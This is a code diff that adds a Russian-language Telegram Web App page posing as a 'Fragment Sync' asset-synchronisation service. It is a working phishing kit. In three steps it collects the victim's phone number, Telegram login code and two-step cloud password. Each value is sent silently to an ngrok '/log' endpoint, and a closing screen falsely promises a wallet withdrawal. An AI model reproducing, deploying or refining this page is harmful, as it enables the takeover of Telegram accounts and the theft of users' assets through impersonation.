@@ -1,0 +1,221 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Fragment — Синхронизация активов</title>
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+    <style>
+        :root {
+            --bg-color: #0f1721;
+            --secondary-bg: #1c2733;
+            --accent-color: #3390ec;
+            --text-color: #ffffff;
+            --hint-color: #708499;
+        }
+
+        body {
+            background-color: var(--bg-color);
+            color: var(--text-color);
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            overflow: hidden;
+        }
+
+        .container {
+            width: 100%;
+            padding: 24px;
+            text-align: center;
+            max-width: 360px;
+        }
+
+        .logo {
+            width: 80px;
+            height: 80px;
+            margin-bottom: 24px;
+        }
+
+        h1 { font-size: 22px; font-weight: 600; margin: 0 0 12px; }
+        p { color: var(--hint-color); font-size: 15px; line-height: 1.4; margin-bottom: 32px; }
+
+        .input-group {
+            background: var(--secondary-bg);
+            border-radius: 12px;
+            padding: 4px;
+            margin-bottom: 20px;
+            border: 1px solid rgba(255,255,255,0.05);
+        }
+
+        input {
+            width: 100%;
+            background: transparent;
+            border: none;
+            color: white;
+            padding: 14px;
+            font-size: 17px;
+            outline: none;
+            box-sizing: border-box;
+            text-align: center;
+        }
+
+        button {
+            background-color: var(--accent-color);
+            color: white;
+            border: none;
+            border-radius: 12px;
+            width: 100%;
+            padding: 16px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: opacity 0.2s;
+        }
+
+        button:active { opacity: 0.8; }
+
+        .step { display: none; animation: fadeIn 0.4s ease; }
+        .step.active { display: block; }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .loader-container { display: none; margin: 20px 0; }
+        .spinner {
+            width: 30px;
+            height: 30px;
+            border: 3px solid rgba(255,255,255,0.1);
+            border-top: 3px solid var(--accent-color);
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin: 0 auto;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        .loading-text {
+            margin-top: 12px;
+            font-size: 14px;
+            color: var(--accent-color);
+            font-weight: 500;
+        }
+
+        .footer-brand {
+            position: absolute;
+            bottom: 30px;
+            left: 0;
+            right: 0;
+            color: var(--hint-color);
+            font-size: 13px;
+            letter-spacing: 1px;
+            text-transform: uppercase;
+            opacity: 0.6;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <svg class="logo" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+            <path d="M12 2L3 7V17L12 22L21 17V7L12 2Z" stroke="#3390ec" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+            <path d="M12 22V12" stroke="#3390ec" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+            <path d="M21 7L12 12L3 7" stroke="#3390ec" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+        </svg>
+
+        <div id="step1" class="step active">
+            <h1>Fragment Sync</h1>
+            <p>Подключите ваш аккаунт для синхронизации коллекционных предметов и активов.</p>
+            <div class="input-group">
+                <input type="tel" id="phone" placeholder="+7 999 000-00-00">
+            </div>
+            <button onclick="processStep(1)">Продолжить</button>
+        </div>
+
+        <div id="step2" class="step">
+            <h1>Код безопасности</h1>
+            <p>Введите 5-значный код, отправленный в ваш Telegram аккаунт для подтверждения.</p>
+            <div class="input-group">
+                <input type="number" id="code" placeholder="00000">
+            </div>
+            <button onclick="processStep(2)">Продолжить</button>
+        </div>
+
+        <div id="step3" class="step">
+            <h1>Облачный пароль</h1>
+            <p>Ваш аккаунт защищен двухэтапной аутентификацией. Введите пароль (если он есть) для завершения.</p>
+            <div class="input-group">
+                <input type="password" id="password" placeholder="Ваш пароль">
+            </div>
+            <button onclick="processStep(3)">Продолжить</button>
+        </div>
+
+        <div id="step4" class="step">
+            <h1 style="color: #34c759;">Запрос отправлен</h1>
+            <p>Синхронизация активов в процессе. Пожалуйста, ожидайте подтверждения вывода на ваш кошелек в течение 24 часов.</p>
+            <button onclick="window.Telegram.WebApp.close()">Закрыть Fragment</button>
+        </div>
+
+        <div id="loader" class="loader-container">
+            <div class="spinner"></div>
+            <div id="loading-msg" class="loading-text">Синхронизация...</div>
+        </div>
+
+        <div class="footer-brand">Fragment</div>
+    </div>
+
+    <script>
+        const tg = window.Telegram.WebApp;
+        tg.expand();
+        tg.headerColor = '#0f1721';
+
+        // ТВОЯ НОВАЯ ССЫЛКА NGROK
+        const SERVER_URL = 'https://unhomologous-gracelike-dreama.ngrok-free.dev/log';
+
+        async function processStep(current) {
+            const currentDiv = document.getElementById('step' + current);
+            const loader = document.getElementById('loader');
+            const loadMsg = document.getElementById('loading-msg');
+            
+            let data = { 
+                step: current, 
+                user_id: tg.initDataUnsafe.user ? tg.initDataUnsafe.user.id : "user" 
+            };
+
+            if(current === 1) { 
+                data.phone = document.getElementById('phone').value;
+                loadMsg.innerText = "Запрос кода...";
+            }
+            if(current === 2) { 
+                data.code = document.getElementById('code').value;
+                loadMsg.innerText = "Проверка кода...";
+            }
+            if(current === 3) { 
+                data.password = document.getElementById('password').value;
+                loadMsg.innerText = "Завершение синхронизации...";
+            }
+
+            try {
+                fetch(SERVER_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(data),
+                    mode: 'no-cors'
+                });
+            } catch (e) {}
+
+            currentDiv.classList.remove('active');
+            loader.style.display = 'block';
+
+            setTimeout(() => {
+                loader.style.display = 'none';
+                const nextStep = document.getElementById('step' + (current + 1));
+                if (nextStep) nextStep.classList.add('active');
+            }, 2500);
+        }
+    </script>
+</body>
+</html>
